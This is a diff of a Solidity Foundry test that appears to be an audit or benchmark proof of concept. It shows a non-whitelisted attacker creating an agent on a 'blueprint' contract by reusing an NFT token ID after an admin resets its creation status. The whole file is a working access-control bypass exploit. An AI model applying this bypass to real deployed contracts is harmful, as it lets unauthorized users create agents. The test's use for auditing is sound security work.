@@ -7,35 +7,44 @@ import "../MockERC721.sol";
 contract Exploit_201_L13_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        address attacker = address(0xBEEF);
+        address victim = address(0xB0B);
+        address attacker = address(0xBAD);
         uint256 tokenId = 1;
-        bytes32 pid = bytes32(uint256(0xCAFE));
-        string memory proposal = "proposal";
-        string memory serverURL = "https://example.com";
 
         MockERC721 nft = new MockERC721();
-        nft.mint(attacker, tokenId);
         blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(victim);
+        nft.mint(victim, tokenId);
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker already whitelisted");
+        bytes32 project1 = keccak256("project-1");
+        vm.prank(victim);
+        blueprint.createAgentWithWhitelistUsers(
+            project1, "proposal-1", address(0), "https://example.com", tokenId
+        );
 
+        blueprint.resetAgentCreationStatus(victim, tokenId);
+        nft.mint(attacker, tokenId);
+
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker is whitelisted");
+
+        bytes32 project2 = keccak256("project-2");
         bytes memory data = abi.encodeWithSignature(
             "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid,
-            proposal,
+            project2,
+            "proposal-2",
             address(0),
-            serverURL,
+            "https://example.com",
             tokenId
         );
 
-        vm.startPrank(attacker);
+        vm.prank(attacker);
         bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-        vm.stopPrank();
-
         assertTrue(ok, "bypass failed");
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker became whitelisted");
-        assertEq(uint256(blueprint.nftTokenIdMap(tokenId)), 1, "NFT not marked used");
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request");
+        assertTrue(
+            blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0),
+            "agent not created for non-whitelisted attacker"
+        );
     }
 }
